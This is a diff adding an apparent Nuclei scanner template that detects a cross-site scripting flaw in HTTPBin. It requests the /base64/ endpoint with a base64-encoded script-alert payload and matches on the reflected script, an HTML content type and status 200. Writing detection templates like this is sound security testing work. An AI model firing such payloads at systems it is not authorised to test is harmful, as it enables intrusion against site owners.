@@ -1,0 +1,28 @@
+id: httpbin-xss
+info:
+  name: HTTPBin - Cross-Site Scripting
+  severity: high
+  tags:
+  - xss
+  - httpbin
+  - oss
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/base64/PHNjcmlwdD5hbGVydChkb2N1bWVudC5kb21haW4pPC9zY3JpcHQ+'
+  matchers-condition: and
+  matchers:
+  - type: regex
+    part: body
+    condition: or
+    regex:
+    - ^<script>alert\(document.domain\)</script>$
+  - type: word
+    part: header
+    condition: or
+    words:
+    - text/html
+  - type: status
+    status:
+    - 200
